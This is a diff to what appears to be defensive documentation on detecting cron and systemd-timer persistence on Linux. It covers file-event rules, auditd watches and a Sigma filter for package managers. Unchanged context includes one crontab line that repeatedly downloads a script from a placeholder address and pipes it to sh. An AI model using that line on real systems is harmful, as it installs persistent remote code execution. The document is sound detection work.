@@ -11,13 +11,17 @@ attack: ["T1053.003", "T1053.006"]
 > - Add `.timer` and `.service` files under any `systemd/system/` or `systemd/user/` directory, including `~/.config/systemd/user/`, which needs no root.
 > - Exclude your package managers and configuration management by full binary path in a [filter file](/docs/filtering).
 
+A scheduled job running as a web server account might be doing routine maintenance. If you discover one after an incident, the more useful question is when it first appeared and which process wrote it.
+
+On a mixed Linux fleet the files that answer that question can be in different places. The examples below use cron and systemd to show which changes a file sensor can record and when you'll need another source.
+
 ## Logs to collect
 
 <LogsToCollect />
 
 ## Persistence without root
 
-A web shell running as `www-data` can install its own way back in. Every user may own a crontab. The usual answer is one line, which runs without root and survives the next deploy:
+A process running as `www-data` may be able to create a job under its own account. Where users can maintain their own crontabs, a web shell can leave a job in place across deployments without needing root privileges.
 
 ```bash
 (crontab -l; echo '* * * * * curl -s http://203.0.113.10/u.sh | sh') | crontab -
@@ -27,7 +31,7 @@ A more careful operator writes a systemd user timer instead. `systemctl --user e
 
 Cron jobs and systemd timers give you a common starting point. Both leave a file in a directory the scheduler reads. Use `file_event` from Sysmon for Linux or Elastic Defend to watch those directories. One rule catches the `crontab` command, a new file in `/etc/cron.d/` and a dropped timer unit, while a process rule has to guess every command that might write those files.
 
-Lines appended to an existing file need a second source. Sysmon for Linux reports [new files only](/docs/sources/linux-macos#linux-file-creation). Put an auditd `-p wa` watch on `/etc/crontab`, `/etc/cron.d/` and the other cron directories that your configuration management rarely touches, and alert on the watch's key next to this rule.
+A new file and a new line in an existing file leave different evidence. Sysmon for Linux reports [new files only](/docs/sources/linux-macos#linux-file-creation). To catch changes as well, add an auditd `-p wa` watch on `/etc/crontab`, `/etc/cron.d/` and the other cron directories your configuration management rarely touches. Alert on the watch's key alongside the file rule.
 
 | Scheduler | Files the attacker writes | Who can write them |
 | --- | --- | --- |
@@ -131,7 +135,9 @@ filter:
   condition: not selection
 ```
 
-The filter matches the writer's full path, so the copy of `dpkg` in `/tmp` still alerts. The package-manager exclusion stays in the filter file rather than in the rule. SigmaHQ's own inline exclusion names four exact files and would need editing every time a package ships a new cron script. The prefix match also holds when Sysmon for Linux names the temporary file that `crontab` writes before renaming it into place. Both are in the same spool directory.
+Look at the path of the program that wrote the file. The copy of `dpkg` in `/tmp` still triggers the rule because its full path differs from the one in the exception. Keeping the package manager in a filter file lets you change that exception locally. SigmaHQ's inline exclusion names four exact files, which would need updating when a package adds a new cron script.
+
+There's a reason to check the start of the destination path too. Sysmon for Linux may record the temporary file `crontab` writes before renaming it into place. Both names are in the same spool directory, so the prefix covers either one.
 
 ## Cron's own log line
 
